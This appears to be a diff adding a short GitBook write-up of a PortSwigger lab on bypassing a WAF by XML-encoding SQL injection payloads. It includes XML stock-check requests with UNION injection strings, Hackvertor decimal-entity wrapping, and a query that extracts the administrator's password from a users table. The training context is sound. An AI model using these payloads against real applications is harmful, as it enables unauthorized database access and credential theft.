@@ -22,3 +22,44 @@ layout:
     visible: true
 ---
 # Bypassing Filters with XML Encoding in SQL Injections
+
+### SQL Injection with Filter Bypass via XML Encoding
+
+{% embed url="https://portswigger.net/web-security/sql-injection/lab-sql-injection-with-filter-bypass-via-xml-encoding" %}
+
+This lab contains an SQL injection vulnerability in the stock verification feature. The results of the request are returned in the application response; So we can use a `UNION` attack to recover data from other tables. \
+The database contains a `users` table containing the user names and passwords of registered users. To solve the lab, perform a SQL injection attack to retrieve admin user IDs, then log in to its account.
+
+Exemples fournis :
+
+{% code overflow="wrap" %}
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<stockCheck>
+  <productId>2</productId>
+  <storeId>2 union select 1</storeId>
+</stockCheck>
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{32FB8608-C2D3-4A07-9E99-943CEF22E474}.png" alt=""><figcaption></figcaption></figure>
+
+* Hackvertor extension — decimal entities
+
+<figure><img src="../../.gitbook/assets/{41215D91-8A2E-4FFF-894D-C1C511F408A8}.png" alt=""><figcaption></figcaption></figure>
+
+{% code overflow="wrap" %}
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<stockCheck>
+  <productId>2</productId>
+  <storeId><@dec_entities>2 union select 1</@dec_entities></storeId>
+</stockCheck>
+
+<@dec_entities>
+2 union select password from users where username='administrator'
+</@dec_entities>
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{27FBB3CC-A538-422C-B9F9-475B42F32210}.png" alt=""><figcaption></figcaption></figure>
